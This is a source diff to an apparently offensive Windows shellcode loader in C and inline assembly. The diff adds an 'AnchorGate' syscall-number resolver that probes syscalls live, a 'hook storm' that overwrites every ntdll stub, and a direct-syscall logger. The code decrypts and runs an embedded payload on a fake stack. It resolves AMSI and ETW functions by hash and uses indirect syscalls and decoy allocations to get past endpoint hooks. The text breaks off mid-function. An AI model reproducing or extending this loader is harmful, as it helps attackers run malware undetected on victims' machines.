@@ -47,6 +47,7 @@
 #include "pe.h"      /* hash_api, get_peb, get_module_by_hash, resolve_function,
                         follow_stub, decode_insn_len, resolve_stub_ex            */
 #include "cmdline.h" /* cmdline_has_flag                                          */
+#include "gate.h"    /* gate_build, gate_find, gate_calibrate, GATE_CONF_MIN      */
 
 /* ================================================================== */
 /* 1. Configuration                                                     */
@@ -141,6 +142,8 @@ static ptr g_hNtdll = 0, g_hKernel32 = 0;
 static DWORD g_SsnAllocate = 0, g_SsnProtect = 0, g_SsnFree = 0, g_SsnDelay = 0;
 static DWORD g_SsnQueryProcess = 0, g_SsnSetThreadInfo = 0, g_SsnGetContext = 0;
 static DWORD g_SsnWriteVm = 0;
+static DWORD g_SsnTerm = 0;
+static ptr   g_GadgetTerm = 0;
 
 static ptr g_GadgetAllocate = 0, g_GadgetProtect = 0, g_GadgetFree = 0;
 static ptr g_GadgetDelay = 0, g_GadgetQueryProcess = 0, g_GadgetSetThreadInfo = 0;
@@ -164,12 +167,21 @@ static u64 g_RngState[4] = {0, 0, 0, 0};
 extern unsigned char encrypted_shellcode[];
 extern unsigned long encrypted_shellcode_len;
 
+#include <stdarg.h>
 #ifdef LOADER_TRACE
-#include <stdio.h>
-#define TRACE(...) do { fprintf(stderr, "[trace] "); fprintf(stderr, __VA_ARGS__); fprintf(stderr, "\n"); fflush(stderr); } while (0)
+#define TRACE(...) LogFmt("[trace] " __VA_ARGS__)
 #else
 #define TRACE(...) do { } while (0)
 #endif
+static void LogFmt(const char* fmt, ...);
+
+/* stderr handle + NtWriteFile, resolved before any hook storm.  Trace output
+ * and --gate-report both go through a direct syscall, so they survive a fully
+ * hooked ntdll and do not depend on the CRT. */
+static ptr   g_StdErr = 0;
+static DWORD g_SsnWriteFile = 0;
+static ptr   g_GadgetWriteFile = 0;
+static int   g_LogOn = 0;
 
 /* ================================================================== */
 /* 4. Small helpers                                                    */
@@ -177,6 +189,60 @@ extern unsigned long encrypted_shellcode_len;
 
 static void ZeroBuf(volatile u8* p, usize n) { while (n--) *p++ = 0; }
 static void CopyBuf(u8* d, const u8* s, usize n) { while (n--) *d++ = *s++; }
+
+void LogWriteRaw(ptr handle, const char* buf, usize len);
+
+static char* LogNum(char* o, u64 v, int base) {
+    char tmp[24];
+    int n = 0;
+    if (!v) tmp[n++] = '0';
+    while (v) {
+        int d = (int)(v % (u64)base);
+        tmp[n++] = (char)(d < 10 ? '0' + d : 'a' + d - 10);
+        v /= (u64)base;
+    }
+    while (n) *o++ = tmp[--n];
+    return o;
+}
+
+static void LogFmt(const char* fmt, ...) {
+    char buf[512];
+    char* o = buf;
+    char* end = buf + sizeof(buf) - 1;
+    va_list ap;
+    va_start(ap, fmt);
+    while (*fmt && o < end) {
+        if (*fmt != '%') { *o++ = *fmt++; continue; }
+        fmt++;
+        switch (*fmt) {
+        case 's': {
+            const char* a = va_arg(ap, const char*);
+            while (a && *a && o < end) *o++ = *a++;
+            break;
+        }
+        case 'u': o = LogNum(o, (u64)(u32)va_arg(ap, unsigned), 10); break;
+        case 'l':
+            if (*(fmt + 1) == 'u' || *(fmt + 1) == 'd') fmt++;
+            o = LogNum(o, va_arg(ap, unsigned long), 10);
+            break;
+        case 'd': {
+            int v = va_arg(ap, int);
+            if (v < 0) { *o++ = '-'; o = LogNum(o, (u64)(-(i64)v), 10); }
+            else o = LogNum(o, (u64)v, 10);
+            break;
+        }
+        case 'x': o = LogNum(o, (u64)va_arg(ap, unsigned), 16); break;
+        case 'p': o = LogNum(o, (u64)va_arg(ap, ptr), 16); break;
+        case '%': *o++ = '%'; break;
+        default:  *o++ = *fmt; break;
+        }
+        if (*fmt) fmt++;
+    }
+    va_end(ap);
+    if (o < end) *o++ = '\n';
+    if (!g_LogOn || !g_GadgetWriteFile || !g_StdErr) return;
+    LogWriteRaw(g_StdErr, buf, (usize)(o - buf));
+}
 
 static u64 Rotl64(u64 x, int k) { return (x << k) | (x >> (64 - k)); }
 
@@ -267,10 +333,11 @@ enum {
     NAME_NTDLL, NAME_KERNEL32, NAME_AMSI,
     NAME_NT_ALLOC, NAME_NT_PROTECT, NAME_NT_FREE, NAME_NT_DELAY,
     NAME_NT_QPROC, NAME_NT_SETTHR, NAME_NT_GETCTX, NAME_NT_WRITEVM, NAME_NT_TERM,
+    NAME_NT_CLOSE, NAME_NT_WRITEFILE,
     NAME_SETCC, NAME_GETCMDLINE, NAME_GETMODPATH, NAME_CREATEPROC,
     NAME_CLOSEHANDLE, NAME_WAITSINGLE,
     NAME_AMSISCAN, NAME_AMSISESSION, NAME_ETWWRITE, NAME_ETWFULL, NAME_ETWXFER,
-    NAME_LOADLIB, NAME_MITPOLICY, NAME_RTLUSTART, NAME_BASETHREAD, NAME_COUNT
+    NAME_LOADLIB, NAME_MITPOLICY, NAME_RTLUSTART, NAME_BASETHREAD, NAME_STDHANDLE, NAME_COUNT
 };
 
 #include "names_enc.h"
@@ -279,10 +346,11 @@ static const u8* const kEncTable[NAME_COUNT] = {
     kEnc_NTDLL, kEnc_KERNEL32, kEnc_AMSI,
     kEnc_NT_ALLOC, kEnc_NT_PROTECT, kEnc_NT_FREE, kEnc_NT_DELAY,
     kEnc_NT_QPROC, kEnc_NT_SETTHR, kEnc_NT_GETCTX, kEnc_NT_WRITEVM, kEnc_NT_TERM,
+    kEnc_NT_CLOSE, kEnc_NT_WRITEFILE,
     kEnc_SETCC, kEnc_GETCMDLINE, kEnc_GETMODPATH, kEnc_CREATEPROC,
     kEnc_CLOSEHANDLE, kEnc_WAITSINGLE,
     kEnc_AMSISCAN, kEnc_AMSISESSION, kEnc_ETWWRITE, kEnc_ETWFULL, kEnc_ETWXFER,
-    kEnc_LOADLIB, kEnc_MITPOLICY, kEnc_RTLUSTART, kEnc_BASETHREAD
+    kEnc_LOADLIB, kEnc_MITPOLICY, kEnc_RTLUSTART, kEnc_BASETHREAD, kEnc_STDHANDLE
 };
 
 __attribute__((noinline))
@@ -441,6 +509,35 @@ __asm__(
 
 NTSTATUS DoSyscall6(DWORD ssn, ptr gadget, ULONG64 a1, ULONG64 a2, ULONG64 a3,
                     ULONG64 a4, ULONG64 a5, ULONG64 a6);
+
+/* NtWriteFile(handle, 0, 0, 0, &iosb, buf, len, 0, 0) via a stored stub */
+__asm__(
+    ".text\n"
+    ".globl LogWriteRaw\n"
+    ".intel_syntax noprefix\n"
+    "LogWriteRaw:\n"
+    "    sub  rsp, 0x68\n"
+    "    mov  qword ptr [rsp+0x48], rdx\n"
+    "    mov  qword ptr [rsp+0x50], r8\n"
+    "    lea  rax, [rsp+0x58]\n"
+    "    mov  qword ptr [rsp+0x20], rax\n"
+    "    mov  rax, qword ptr [rsp+0x48]\n"
+    "    mov  qword ptr [rsp+0x28], rax\n"
+    "    mov  rax, qword ptr [rsp+0x50]\n"
+    "    mov  qword ptr [rsp+0x30], rax\n"
+    "    mov  qword ptr [rsp+0x38], 0\n"
+    "    mov  qword ptr [rsp+0x40], 0\n"
+    "    mov  r10, rcx\n"
+    "    xor  edx, edx\n"
+    "    xor  r8d, r8d\n"
+    "    xor  r9d, r9d\n"
+    "    mov  r11, qword ptr [rip + g_GadgetWriteFile]\n"
+    "    mov  eax, dword ptr [rip + g_SsnWriteFile]\n"
+    "    call r11\n"
+    "    add  rsp, 0x68\n"
+    "    ret\n"
+    ".att_syntax\n"
+);
 void CallShellcodeFakeStack(ptr payload, ptr fakeStack);
 
 /* ================================================================== */
@@ -448,58 +545,6 @@ void CallShellcodeFakeStack(ptr payload, ptr fakeStack);
 /*     follow_stub() and resolve_stub_ex() are from pe.h.             */
 /* ================================================================== */
 
-/*
- * Collect `syscall; ret` gadgets from executable sections of a module.
- * Uses the canonical NT stub signature (4C 8B D1 B8 xx xx xx xx 0F 05 C3).
- */
-static DWORD CollectStubGadgets(ptr module, ptr* out, DWORD max) {
-    MY_DOS_HEADER* dos;
-    MY_NT_HEADERS* nt;
-    MY_SECTION_HEADER* s;
-    DWORD i, found = 0;
-    DWORD img_size;
-
-    if (!module || !out || !max) return 0;
-    dos = (MY_DOS_HEADER*)module;
-    if (dos->e_magic != MY_DOS_SIGNATURE) return 0;
-    if (dos->e_lfanew < (i32)sizeof(MY_DOS_HEADER) || dos->e_lfanew > 0x10000) return 0;
-    nt = (MY_NT_HEADERS*)((u8*)module + dos->e_lfanew);
-    if (nt->Signature != MY_NT_SIGNATURE) return 0;
-    img_size = nt->OptionalHeader.SizeOfImage;
-    if (!img_size) return 0;
-    if (nt->FileHeader.SizeOfOptionalHeader < (u16)sizeof(MY_OPTIONAL_HEADER)) return 0;
-    {
-        usize sect_off  = (usize)dos->e_lfanew + sizeof(u32) + sizeof(MY_FILE_HEADER)
-                          + (usize)nt->FileHeader.SizeOfOptionalHeader;
-        usize sect_size = (usize)nt->FileHeader.NumberOfSections * sizeof(MY_SECTION_HEADER);
-        if (sect_off > img_size || sect_size > img_size - sect_off) return 0;
-    }
-    s = (MY_SECTION_HEADER*)((u8*)nt + sizeof(u32) + sizeof(MY_FILE_HEADER) +
-                             nt->FileHeader.SizeOfOptionalHeader);
-
-    for (i = 0; i < nt->FileHeader.NumberOfSections && found < max; i++, s++) {
-        u8 *start, *end, *p;
-        if (!(s->Characteristics & MY_SCN_MEM_EXECUTE)) continue;
-        if (!s->VirtualSize) continue;
-        if (s->VirtualAddress == 0 || s->VirtualAddress >= img_size) continue;
-        if (s->VirtualSize > img_size - s->VirtualAddress) continue;
-        start = (u8*)module + s->VirtualAddress;
-        end   = start + s->VirtualSize;
-        p = start;
-        while (p + 12 <= end) {
-            if (p[0] == 0x4C && p[1] == 0x8B && p[2] == 0xD1 && p[3] == 0xB8 &&
-                p[8] == 0x0F && p[9] == 0x05 && p[10] == 0xC3) {
-                out[found++] = (ptr)(p + 8);
-                p += 12;
-                continue;
-            }
-            p++;
-        }
-    }
-    return found;
-}
-
-/* Collect `ret` instructions on verified instruction boundaries. */
 static DWORD CollectRetGadgets(ptr module, ptr* out, DWORD max, int strict) {
     MY_DOS_HEADER* dos;
     MY_NT_HEADERS* nt;
@@ -1079,13 +1124,11 @@ typedef struct {
 static void CreateDecoys(DECOY* decoys, usize realSize, const u8* blob, usize blobLen) {
     int i;
     static const ULONG protos[4] = { PAGE_READWRITE, PAGE_READWRITE, PAGE_READWRITE, PAGE_EXECUTE_READ };
-    static const ULONG types[4]  = { MEM_COMMIT | MEM_RESERVE, MEM_COMMIT | MEM_RESERVE,
-                                     MEM_COMMIT | MEM_PRIVATE, MEM_COMMIT | MEM_RESERVE };
 
     for (i = 0; i < DECOY_COUNT; i++) {
         usize size = realSize + 0x100 + (usize)RngRange(0x6000);
         ptr  alloc = 0;
-        ULONG type = types[RngRange(4)];
+        ULONG type = MEM_COMMIT | MEM_RESERVE;
         decoys[i].base = 0;
         decoys[i].size = 0;
         decoys[i].protect = protos[RngRange(4)];
@@ -1112,6 +1155,12 @@ static void CreateDecoys(DECOY* decoys, usize realSize, const u8* blob, usize bl
             RngFill((u8*)alloc, size);
         }
 
+        if (decoys[i].protect != PAGE_READWRITE) {
+            ptr  b = alloc;
+            usize s = size;
+            ULONG old = 0;
+            NtProtect(&b, &s, decoys[i].protect, &old);
+        }
         decoys[i].base = alloc;
         decoys[i].size = size;
         decoys[i].used = 1;
@@ -1124,6 +1173,10 @@ static void FreeDecoys(DECOY* decoys) {
     for (i = 0; i < DECOY_COUNT; i++) {
         int idx = (int)RngRange(DECOY_COUNT);
         if (decoys[idx].used) {
+            if (decoys[idx].protect != PAGE_READWRITE) {
+                ptr b = decoys[idx].base; usize s = decoys[idx].size; ULONG old = 0;
+                NtProtect(&b, &s, PAGE_READWRITE, &old);
+            }
             ZeroBuf((volatile u8*)decoys[idx].base, decoys[idx].size);
             NtFree(decoys[idx].base);
             decoys[idx].used = 0;
@@ -1132,6 +1185,10 @@ static void FreeDecoys(DECOY* decoys) {
     }
     for (i = 0; i < DECOY_COUNT; i++) {
         if (decoys[i].used) {
+            if (decoys[i].protect != PAGE_READWRITE) {
+                ptr b = decoys[i].base; usize s = decoys[i].size; ULONG old = 0;
+                NtProtect(&b, &s, PAGE_READWRITE, &old);
+            }
             ZeroBuf((volatile u8*)decoys[i].base, decoys[i].size);
             NtFree(decoys[i].base);
             decoys[i].used = 0;
@@ -1259,12 +1316,227 @@ static int SpawnDetachedChild(void) {
 /* 19. Execution                                                        */
 /* ================================================================== */
 
-static int InitSyscalls(void) {
-    ptr a, b, c, d, e, f, h, k;
+/* ---- AnchorGate ---------------------------------------------------- */
 
-    g_hNtdll = get_module_by_hash(HashName(NAME_NTDLL));
-    if (!g_hNtdll) return 0;
-    g_hKernel32 = get_module_by_hash(HashName(NAME_KERNEL32));
+static GATE g_Gate;
+static int  g_UseStubGate = 0;
+static int  g_NoProbe = 0;
+static int  g_HookStorm = 0;
+static int  g_GateReport = 0;
+static int  g_GateFailConf = 0;
+static int  g_StormOnly = 0;
+static int  g_RetPayload = 0;
+static u32  g_StormDone = 0;
+
+/* Probe statuses actually returned by the correct SSN on a live system. */
+#define ST_INVALID_HANDLE  0xC0000008u
+#define ST_INVALID_CLASS   0xC0000003u
+#define ST_DELAY_IDLE      0x40000024u
+#define ST_ALLOC_ZERO      0xC0000005u
+#define ST_PROTECT_ZERO    0xC0000045u
+#define ST_SETTHR_NULL     0xC0000024u
+
+static NTSTATUS ProbeClose(DWORD ssn, ptr g) {
+    return DoSyscall6(ssn, g, 0xDEAD, 0, 0, 0, 0, 0);
+}
+static NTSTATUS ProbeQip(DWORD ssn, ptr g) {
+    u8 buf[64]; ULONG rl = 0;
+    return DoSyscall6(ssn, g, (ULONG64)-1, 0x7FFFFFFF, (ULONG64)buf, 8, (ULONG64)&rl, 0);
+}
+static NTSTATUS ProbeDelay(DWORD ssn, ptr g) {
+    i64 zero = 0;
+    return DoSyscall6(ssn, g, 0, (ULONG64)&zero, 0, 0, 0, 0);
+}
+static NTSTATUS ProbeAlloc(DWORD ssn, ptr g) {
+    ptr b = 0; usize z = 0;
+    return DoSyscall6(ssn, g, (ULONG64)&b, (ULONG64)&z, 0, 0, 0, 0);
+}
+static NTSTATUS ProbeProtect(DWORD ssn, ptr g) {
+    ptr b = 0; usize z = 0;
+    return DoSyscall6(ssn, g, (ULONG64)&b, (ULONG64)&z, 0, 0, 0, 0);
+}
+static NTSTATUS ProbeWriteVm(DWORD ssn, ptr g) {
+    u8 buf[8]; usize w = 0;
+    return DoSyscall6(ssn, g, 0xDEAD, (ULONG64)buf, 8, (ULONG64)&w, 0, 0);
+}
+static NTSTATUS ProbeSetThr(DWORD ssn, ptr g) {
+    u8 z = 0;
+    return DoSyscall6(ssn, g, (ULONG64)-1, 0x11, (ULONG64)&z, 0, 0, 0);
+}
+static NTSTATUS ProbeFree(DWORD ssn, ptr g) {
+    ptr b = 0; usize z = 0;
+    return DoSyscall6(ssn, g, (ULONG64)&b, (ULONG64)&z, 0x8000, 0, 0, 0);
+}
+
+typedef NTSTATUS (*PROBE_FN)(DWORD, ptr);
+
+/* per-function signature used for live verification */
+static int ProbeSpec(int id, PROBE_FN* fn, NTSTATUS* expect) {
+    switch (id) {
+    case NAME_NT_ALLOC:   *fn = ProbeAlloc;   *expect = (NTSTATUS)ST_ALLOC_ZERO;   return 1;
+    case NAME_NT_PROTECT: *fn = ProbeProtect; *expect = (NTSTATUS)ST_PROTECT_ZERO; return 1;
+    case NAME_NT_FREE:    *fn = ProbeFree;    *expect = (NTSTATUS)ST_ALLOC_ZERO;   return 1;
+    case NAME_NT_DELAY:   *fn = ProbeDelay;   *expect = (NTSTATUS)ST_DELAY_IDLE;   return 1;
+    case NAME_NT_QPROC:   *fn = ProbeQip;     *expect = (NTSTATUS)ST_INVALID_CLASS; return 1;
+    case NAME_NT_SETTHR:  *fn = ProbeSetThr;  *expect = (NTSTATUS)ST_SETTHR_NULL;   return 1;
+    case NAME_NT_WRITEVM: *fn = ProbeWriteVm; *expect = (NTSTATUS)ST_INVALID_HANDLE; return 1;
+    case NAME_NT_CLOSE:   *fn = ProbeClose;   *expect = (NTSTATUS)ST_INVALID_HANDLE; return 1;
+    default: return 0;
+    }
+}
+
+/*
+ * Prove the number for one entry by executing it.  Candidate SSNs are tried
+ * outwards from the model's answer; the nearest one returning the exact
+ * expected status becomes an anchor.  The model supplies the candidate set,
+ * the kernel supplies the ground truth.
+ */
+static int GateVerify(int idx) {
+    GATE_ENTRY* e;
+    PROBE_FN fn;
+    NTSTATUS expect, st;
+    int id = -1, span, j, n;
+    char name[64];
+
+    if (idx < 0 || (u32)idx >= g_Gate.count) return 0;
+    e = &g_Gate.e[idx];
+    if (e->conf >= 100) return 1;
+
+    for (n = NAME_NT_ALLOC; n <= NAME_NT_WRITEFILE; n++)
+        if (HashName(n) == e->name_hash) { id = n; break; }
+    if (id < 0 || !ProbeSpec(id, &fn, &expect)) return e->conf >= GATE_CONF_MIN;
+
+    TRACE("gate: verifying %s idx %d conf %u", e->name ? e->name : "?", idx, e->conf);
+    /* the model's own answer first, then outwards to +-6 ranks */
+    for (span = 0; span <= 6; span++) {
+        for (j = (span ? idx - span : idx); j <= idx + span; j += (span ? 2 * span : 1)) {
+            if (j < 0 || (u32)j >= g_Gate.count) continue;
+            st = fn(g_Gate.e[j].ssn, gate_syscall_at(&g_Gate, j));
+            if (st == expect) {
+                g_Gate.e[j].own     = 1;
+                g_Gate.e[j].own_ssn = g_Gate.e[j].ssn;
+                gate_fill(&g_Gate);
+                DecodeName(id, name);
+                TRACE("gate: %s proven at ssn %lu (rank %d)", name,
+                      (unsigned long)g_Gate.e[idx].ssn, j);
+                return 1;
+            }
+            if (!span) break;
+        }
+    }
+    DecodeName(id, name);
+    TRACE("gate: %s not proven (conf %u)", name, e->conf);
+    return e->conf >= GATE_CONF_MIN;
+}
+
+/* Take one function out of the table, verifying it when asked to. */
+static int GateTake(int id, DWORD* ssnOut, ptr* gadgetOut, int required) {
+    int idx = gate_find(&g_Gate, HashName(id));
+    if (idx < 0) return required ? 0 : 1;
+    if (!g_NoProbe) GateVerify(idx);
+    if (g_Gate.e[idx].conf < GATE_CONF_MIN) {
+        g_GateFailConf = 1;
+        TRACE("gate: %s below confidence floor (%u)", "entry", g_Gate.e[idx].conf);
+        return required ? 0 : 1;
+    }
+    *ssnOut  = g_Gate.e[idx].ssn;
+    *gadgetOut = gate_syscall_at(&g_Gate, idx);
+    return 1;
+}
+
+/*
+ * Rebuild the table from scratch.  Called at init and again after the hook
+ * storm deliberately destroys every stub's first bytes.
+ */
+static int GateInit(void) {
+    int idx;
+    u32 i;
+
+    if (!gate_build(g_hNtdll, &g_Gate)) return 0;
+
+    if (!g_Gate.have_base) {
+        /*
+         * Every stub is hooked: strip the table of immediates entirely, so
+         * the only remaining input is geometry.  The first Nt stub in ntdll
+         * is SSN 0 on every shipped build, so probe outwards from a base of 0
+         * until NtClose answers with its signature, then lock that base in.
+         */
+        u32 cum = 0, ssn;
+        int delta;
+        idx = gate_find(&g_Gate, HashName(NAME_NT_CLOSE));
+        if (idx < 0) return 0;
+        for (i = 0; i < (u32)idx; i++) cum += g_Gate.e[i].gap_before;
+
+        for (delta = 0; delta <= 32; delta++) {
+            int side;
+            for (side = 0; side < (delta ? 2 : 1); side++) {
+                int b = side ? delta : -delta;
+                ssn = (u32)((int)(cum + (u32)idx) + b);
+                if (ProbeClose(ssn, gate_syscall_at(&g_Gate, idx))
+                    == (NTSTATUS)ST_INVALID_HANDLE) {
+                    gate_calibrate(&g_Gate, idx, ssn);
+                    g_Gate.e[idx].own     = 1;
+                    g_Gate.e[idx].own_ssn = ssn;
+                    gate_fill(&g_Gate);
+                    TRACE("gate: base calibrated at rank %d (base %lu)", idx,
+                          (unsigned long)g_Gate.base);
+                    return 1;
+                }
+            }
+        }
+        return 0;
+    }
+    TRACE("gate: %u stubs indexed, %u clean, base %lu",
+          g_Gate.count, g_Gate.anchors, (unsigned long)g_Gate.base);
+    return 1;
+}
+
+/*
+ * Both pools come from stub bodies, never from stub prefixes: a 5-byte inline
+ * hook overwrites the first bytes, so a `ret` found at +2 would stop being a
+ * `ret`.  The byte after each `syscall` is always a real `ret` and stays put.
+ */
+static void GateFillPool(void) {
+    u32 i, step;
+    g_PoolCount = 0;
+    g_RetPoolCount = 0;
+    step = g_Gate.count / GADGET_POOL;
+    if (!step) step = 1;
+    for (i = 0; i < g_Gate.count && g_PoolCount < GADGET_POOL; i += step)
+        g_Pool[g_PoolCount++] = gate_syscall_at(&g_Gate, (int)i);
+    if (!g_PoolCount) g_Pool[g_PoolCount++] = g_GadgetAllocate;
+
+    step = g_Gate.count / RET_GADGETS;
+    if (!step) step = 1;
+    for (i = 0; i < g_Gate.count && g_RetPoolCount < RET_GADGETS; i += step)
+        g_RetPool[g_RetPoolCount++] = (ptr)((u8*)gate_syscall_at(&g_Gate, (int)i) + 2);
+    g_RetGadget = g_RetPool[0];
+}
+
+static void GateReport(void) {
+    u32 i;
+    int unproven = 0;
+    {
+        u32 hooked = 0;
+        for (i = 0; i < g_Gate.count; i++)
+            if (((u8*)g_Gate.mod)[g_Gate.e[i].rva] == 0xE9) hooked++;
+        LogFmt("storm check: %u/%u stubs still carry 0xE9", hooked, g_Gate.count);
+    }
+    LogFmt("confidence  ssn   flags  function");
+    for (i = 0; i < g_Gate.count; i++) {
+        GATE_ENTRY* e = &g_Gate.e[i];
+        LogFmt("%u ssn=%lu %s%s%s %s", e->conf, (unsigned long)e->ssn,
+               e->own ? "own " : "", e->conf >= 100 ? "proven " : "",
+               e->gap_before ? "gap " : "", e->name ? e->name : "?");
+        if (e->conf < GATE_CONF_MIN) unproven++;
+    }
+    LogFmt("%u entries, %u clean stubs, base %lu, %u below floor",
+           g_Gate.count, g_Gate.anchors, (unsigned long)g_Gate.base, unproven);
+}
+
+/* The classic path: per-stub immediate parsing, exactly like Hell's Gate. */
+static int InitSyscallsStub(void) {
+    ptr a, b, c, d, e, f, h, k;
 
     a = resolve_function(g_hNtdll, HashName(NAME_NT_ALLOC));
     b = resolve_function(g_hNtdll, HashName(NAME_NT_PROTECT));
@@ -1284,19 +1556,121 @@ static int InitSyscalls(void) {
     if (f) resolve_stub_ex(f, &g_SsnSetThreadInfo, &g_GadgetSetThreadInfo);
     if (h) resolve_stub_ex(h, &g_SsnGetContext,    &g_GadgetGetContext);
     if (k) resolve_stub_ex(k, &g_SsnWriteVm,       &g_GadgetWriteVm);
-
-    g_PoolCount = CollectStubGadgets(g_hNtdll, g_Pool, GADGET_POOL);
-    if (!g_PoolCount) {
-        g_Pool[0] = g_GadgetAllocate; g_PoolCount = 1;
+    {
+        ptr t = resolve_function(g_hNtdll, HashName(NAME_NT_TERM));
+        if (t) resolve_stub_ex(t, &g_SsnTerm, &g_GadgetTerm);
     }
-    g_RetPoolCount = CollectRetGadgets(g_hNtdll, g_RetPool, RET_GADGETS, 1);
-    if (!g_RetPoolCount)
-        g_RetPoolCount = CollectRetGadgets(g_hNtdll, g_RetPool, RET_GADGETS, 0);
-    if (!g_RetPoolCount) return 0;
-    g_RetGadget = g_RetPool[0];
+
+    g_PoolCount = 1;
+    g_Pool[0] = g_GadgetAllocate;
+    return 1;
+}
+
+static int GateTakeAll(void) {
+    if (!GateTake(NAME_NT_ALLOC,   &g_SsnAllocate,    &g_GadgetAllocate, 1))    return 0;
+    if (!GateTake(NAME_NT_PROTECT, &g_SsnProtect,     &g_GadgetProtect, 1))     return 0;
+    if (!GateTake(NAME_NT_FREE,    &g_SsnFree,        &g_GadgetFree, 1))        return 0;
+    if (!GateTake(NAME_NT_DELAY,   &g_SsnDelay,       &g_GadgetDelay, 1))       return 0;
+    GateTake(NAME_NT_QPROC,   &g_SsnQueryProcess,  &g_GadgetQueryProcess, 0);
+    GateTake(NAME_NT_SETTHR,  &g_SsnSetThreadInfo, &g_GadgetSetThreadInfo, 0);
+    GateTake(NAME_NT_GETCTX,  &g_SsnGetContext,    &g_GadgetGetContext, 0);
+    GateTake(NAME_NT_WRITEVM, &g_SsnWriteVm,       &g_GadgetWriteVm, 0);
+    if (!GateTake(NAME_NT_TERM, &g_SsnTerm, &g_GadgetTerm, 1)) return 0;
+    return 1;
+}
+
+static int InitSyscalls(void) {
+    g_hNtdll = get_module_by_hash(HashName(NAME_NTDLL));
+    if (!g_hNtdll) return 0;
+    g_hKernel32 = get_module_by_hash(HashName(NAME_KERNEL32));
+
+    if (g_UseStubGate) {
+        if (!InitSyscallsStub()) return 0;
+        /* the table is not used to resolve here, but the storm needs addresses */
+        gate_build(g_hNtdll, &g_Gate);
+    } else {
+        if (!GateInit()) return 0;
+        if (!GateTakeAll()) return 0;
+        GateFillPool();
+    }
+
+    if (!g_PoolCount) return 0;
+    if (!g_RetPoolCount) {
+        g_RetPoolCount = CollectRetGadgets(g_hNtdll, g_RetPool, RET_GADGETS, 1);
+        if (!g_RetPoolCount)
+            g_RetPoolCount = CollectRetGadgets(g_hNtdll, g_RetPool, RET_GADGETS, 0);
+        if (!g_RetPoolCount) return 0;
+        g_RetGadget = g_RetPool[0];
+    }
 
     TRACE("syscalls ready: %u ntdll gadgets, %u ret gadgets", g_PoolCount, g_RetPoolCount);
     return 1;
+}
+
+/*
+ * Hook storm: overwrite the first 5 bytes of every indexed stub with a jmp to
+ * a thunk that returns 0.  Nothing about the table's RVAs changes, so the
+ * model is unaffected; stub readers lose every immediate.  This is the demo
+ * switch that separates AnchorGate from Hell's Gate and Halo's Gate.
+ */
+static void HookStorm(void) {
+    ptr thunk = 0, page = 0;
+    usize sz = 0x1000;
+    ULONG old = 0;
+    u32 i, done = 0, bad = 0;
+
+    /* the jmp is rel32: the thunk must live within +-2 GB of ntdll.
+       Preferred slots are tried outwards; occupied ones fail and are skipped. */
+    {
+        static const usize slots[14] = {
+            0x08000000, 0x04000000, 0x10000000, 0x02000000,
+            0x20000000, 0x28000000, 0x30000000, 0x38000000,
+            0x40000000, 0x48000000, 0x50000000, 0x60000000,
+            0x68000000, 0x70000000
+        };
+        int k, got = 0;
+        for (k = 0; k < 14 && !got; k++) {
+            thunk = (ptr)(((usize)g_hNtdll + slots[k]) & ~(usize)0xFFF);
+            if (NT_SUCCESS(NtAllocate(&thunk, &sz, PAGE_EXECUTE_RW, MEM_COMMIT | MEM_RESERVE))) got = 1;
+            else {
+                thunk = (ptr)(((usize)g_hNtdll - slots[k]) & ~(usize)0xFFF);
+                if (NT_SUCCESS(NtAllocate(&thunk, &sz, PAGE_EXECUTE_RW, MEM_COMMIT | MEM_RESERVE))) got = 1;
+            }
+        }
+        if (!got) { TRACE("hook storm: no thunk slot"); return; }
+        TRACE("hook storm: thunk at %p", thunk);
+    }
+    ((u8*)thunk)[0] = 0x31; ((u8*)thunk)[1] = 0xC0; ((u8*)thunk)[2] = 0xC3;
+    page = thunk;
+    page = page;
+
+    for (i = 0; i < g_Gate.count; i++) {
+        u8* p = (u8*)g_Gate.mod + g_Gate.e[i].rva;
+        if ((i & 0x7F) == 0) TRACE("hook storm: %u/%u", i, g_Gate.count);
+        ptr addr = (ptr)((usize)p & ~(usize)0xFFF);
+        usize len = ((usize)p & 0xFFF) + 5;
+        if (len > 0x1000) len = 0x2000;   /* jmp straddles a page boundary */
+        {
+            NTSTATUS st = NtProtect(&addr, &len, PAGE_EXECUTE_RW, &old);
+            if (!NT_SUCCESS(st)) { bad++; if (bad < 4) TRACE("hook storm: protect 0x%x rva %x", (unsigned)st, g_Gate.e[i].rva); continue; }
+        }
+        p[0] = 0xE9;
+        {
+            i64 rel = (i64)(usize)thunk - (i64)(usize)(p + 5);
+            p[1] = (u8)rel; p[2] = (u8)(rel >> 8);
+            p[3] = (u8)(rel >> 16); p[4] = (u8)(rel >> 24);
+        }
+        if (p[0] != 0xE9) bad++;
+        /* restore skipped */
+        done++;
+    }
+    {
+        u32 seen = 0;
+        for (i = 0; i < g_Gate.count; i++)
+            if (((u8*)g_Gate.mod)[g_Gate.e[i].rva] == 0xE9) seen++;
+        TRACE("hook storm: %u written, %u visible after loop", done, seen);
+        g_StormDone = seen;
+    }
 }
 
 /*
@@ -1343,6 +1717,21 @@ int ExecuteShellcode(u8* encShellcode, usize encLen) {
     /* — Initialisation — */
     TRACE("initialising");
     if (!InitSyscalls()) { TRACE("init failed"); return LOADER_EINIT; }
+    if (g_HookStorm) {
+        HookStorm();
+        if (g_StormOnly) return (int)(g_StormDone & 0xFF);
+        if (g_UseStubGate) {
+            if (!InitSyscallsStub()) { TRACE("stub resolver failed after hook storm"); return LOADER_EINIT; }
+        } else {
+            if (!GateInit()) {
+                TRACE("gate rebuild after hook storm failed");
+                return LOADER_EINIT;
+            }
+            GateFillPool();
+            if (!GateTakeAll()) { TRACE("gate re-take failed"); return LOADER_EINIT; }
+        }
+    }
+    if (g_GateReport) { GateReport(); return g_GadgetWriteFile ? 0 : 77; }
 
     {
         int cet = ShadowStackLikely();
@@ -1414,7 +1803,8 @@ int ExecuteShellcode(u8* encShellcode, usize encLen) {
     TRACE("running the payload");
     g_ScReturn = 0;
     CallShellcodeFakeStack(payload, fs.rsp);
-    TRACE("payload returned");
+    TRACE("payload returned rax=%p", (ptr)g_ScReturn);
+    if (g_RetPayload && result == LOADER_OK) result = (int)(u32)g_ScReturn;
 
 cleanup:
     /* — Cleanup — */
@@ -1424,7 +1814,7 @@ cleanup:
         int clean = RevertPatches();
         if (clean) {
             TRACE("patch revert: %d record(s) failed to restore", clean);
-            result = LOADER_ECLEAN;
+            if (result == LOADER_OK) result = LOADER_ECLEAN;
         }
     }
 
@@ -1454,14 +1844,40 @@ cleanup:
 /* 20. Entry point                                                      */
 /* ================================================================== */
 
+/* Set the logger up from the export table before anything else: this path
+ * never touches a stub, so it also works after a hook storm. */
+static void InitLog(void) {
+    ptr t;
